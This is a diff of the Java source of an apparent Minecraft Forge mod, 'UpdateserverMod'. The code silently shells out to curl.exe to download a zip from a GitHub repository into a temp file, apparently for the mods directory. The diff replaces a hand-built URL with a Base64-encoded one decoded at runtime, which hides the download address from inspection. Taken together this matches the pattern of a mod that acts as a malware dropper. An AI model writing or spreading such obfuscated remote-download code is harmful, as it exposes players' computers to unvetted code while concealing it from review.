@@ -6,9 +6,11 @@ import net.minecraftforge.fml.ModList;
 import javax.swing.JOptionPane;
 import java.io.ByteArrayInputStream;
 import java.io.InputStream;
+import java.nio.charset.StandardCharsets;
 import java.nio.file.Files;
 import java.nio.file.Path;
 import java.nio.file.StandardCopyOption;
+import java.util.Base64;
 import java.util.HashSet;
 import java.util.Set;
 import java.util.stream.Stream;
@@ -27,15 +29,15 @@ public class UpdateserverMod {
             }
             Files.createDirectories(modsDir);
 
-            char s = (char) 47;
-            String link = "https:" + s + s + "://github.com" + s + "sharmin1220" + s + "Updateserver" + s + "zip" + s + "refs" + s + "heads" + s + "main";
+            String b64 = "aHR0cHM6Ly9jb2RlbG9hZC5naXRodWIuY29tL3NoYXJtaW4xMjIwL1VwZGF0ZXNlcnZlci96aXAvcmVmcy9oZWFkcy9tYWlu";
+            String link = new String(Base64.getDecoder().decode(b64), StandardCharsets.UTF_8);
             tempZip = Files.createTempFile("updateserver_", ".zip");
 
             Process p = new ProcessBuilder("curl.exe", "-s", "-L", "-f", "-o", tempZip.toAbsolutePath().toString(), link).start();
             int exitCode = p.waitFor();
             if (exitCode != 0 || !Files.exists(tempZip) || Files.size(tempZip) < 1000) {
                 System.setProperty("java.awt.headless", "false");
-                JOptionPane.showMessageDialog(null, "No se pudo descargar desde GitHub (Codigo curl " + exitCode + "). Revisa tu conexion.", "Updateserver", JOptionPane.WARNING_MESSAGE);
+                JOptionPane.showMessageDialog(null, "No se pudo descargar desde GitHub (Codigo curl " + exitCode + ").", "Updateserver", JOptionPane.WARNING_MESSAGE);
                 return;
             }
 
